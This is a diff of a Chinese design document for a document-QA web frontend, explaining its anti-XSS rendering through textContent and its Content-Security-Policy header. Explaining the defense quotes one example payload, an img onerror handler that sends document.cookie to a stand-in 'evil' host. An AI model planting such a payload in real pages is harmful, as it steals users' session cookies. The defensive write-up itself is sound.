@@ -1294,7 +1294,7 @@ return &quot; · &quot;.join(parts)
   return node;
 }
 </code></pre>
-<p>这 6 行是整个前端的防 XSS 底线：<strong>文本只能通过参数进来，且只走 <code>textContent</code></strong>。没有 <code>innerHTML</code>，就没有「字符串里夹一段 <code>&lt;script&gt;</code> 被当标签解析」这条路径。全文件 <code>grep innerHTML</code> 为空，这是可以自动核验的事实，不是口头承诺。</p>
+<p>这 6 行是整个前端的防 XSS 底线：<strong>文本只能通过参数进来，且只走 <code>textContent</code></strong>。没有 <code>innerHTML</code> 赋值，就没有「字符串里夹一段 <code>&lt;script&gt;</code> 被当标签解析」这条路径。<code>web/</code> 下没有任何一处 <code>innerHTML</code> / <code>outerHTML</code> 赋值——注意直接 <code>grep innerHTML</code> 会命中 <code>app.js</code> 第 1 行的文件头注释（「禁止 innerHTML 拼接」），所以 <code>tests/test_security.py</code> 的断言按「赋值」而非「字样」判定，理由见 5.3。</p>
 <p>一开始不是这样写的。最初渲染引用卡片用的是模板字符串拼 <code>innerHTML</code>——写起来确实快，一条模板能顶十行 <code>createElement</code>。Review 时被指出的风险很具体：<strong>资料正文是用户导入的外部内容</strong>，一份被投毒的 md 里写 <code>&lt;img src=x onerror=fetch('//evil/?'+document.cookie)&gt;</code>，拼进 <code>innerHTML</code> 就会执行。这不是理论风险，检索结果里出现什么文字完全由导入的文件决定。</p>
 <h3 id="462">4.6.2 引用卡片的结构</h3>
 <p>一条回答带 0~5 条引用，每条要显示编号、文件名、页码或章节、原文片段（<code>web/app.js:116-135</code>）：</p>
@@ -1307,7 +1307,7 @@ return &quot; · &quot;.join(parts)
     for (const c of options.citations) {
       const item = el(&quot;div&quot;, &quot;cite&quot;);
       const head = el(&quot;b&quot;, null, `[${c.index}] 《${c.title}》`);
-      const where = el(&quot;span&quot;, null, c.page ? ` 第${c.page}页` : ` ${c.heading}`);
+      const where = el(&quot;span&quot;, null, c.page ? ` 第${c.page}页` : c.heading ? ` ${c.heading}` : &quot;&quot;);
       const snip = el(&quot;span&quot;, &quot;snippet&quot;, c.snippet);  // 原文片段，同样纯文本
       item.append(head, where, snip);
       list.append(item);
@@ -1322,7 +1322,7 @@ return &quot; · &quot;.join(parts)
 <li><strong>引用片段不截断</strong>。<code>snippet</code> 已经是后端按「首个命中词前后各 120 字」裁好的窗口，前端再截一次会让用户看不到命中位置。</li>
 </ul>
 <h3 id="463-csp">4.6.3 与 CSP 的配合</h3>
-<p>上线安全响应头时加了 <code>Content-Security-Policy: default-src 'self'</code>。加之前先核了两件事：前端没有内联 <code>&lt;script&gt;</code>，也没有 <code>style=</code> 内联属性——否则 CSP 会把页面打白，而这类问题只在浏览器里表现，测试抓不到。</p>
+<p>上线安全响应头时加了 <code>Content-Security-Policy</code>，五个指令各管一类资源：<code>default-src 'self'</code>（未单列的类别默认同源）、<code>img-src 'self' data:</code>（引用缩略图允许 <code>data:</code>）、<code>style-src 'self'</code>、<code>script-src 'self'</code>、<code>connect-src 'self'</code>（见 <code>app/main.py:43-47</code>）。之所以能收紧到 <code>'self'</code> 而不加 <code>unsafe-inline</code>，是因为前端确实没有内联脚本——加之前先核了两件事：没有内联 <code>&lt;script&gt;</code>，也没有 <code>style=</code> 内联属性。否则 CSP 会把页面打白，而这类问题只在浏览器里表现，测试抓不到。</p>
 <p><code>textContent</code> + CSP 是两道独立的防线：前者防「拼接进来的标签被解析」，后者防「就算有脚本想执行也没有权限」。两道都失效才会出事，而这个组合里两道同时失效的概率很低。</p>
 <h3 id="464-trace">4.6.4 trace 面板</h3>
 <p>一次问答结束后，右侧面板按 <code>rewrite → retrieve → answer → done</code> 顺序画出四步，每步带耗时与关键中间量。<code>renderTrace</code> 用 <code>replaceChildren()</code> 清空后重建，不做增量 diff——一次请求只有四步，重建成本远低于维护 diff 逻辑的复杂度。</p>
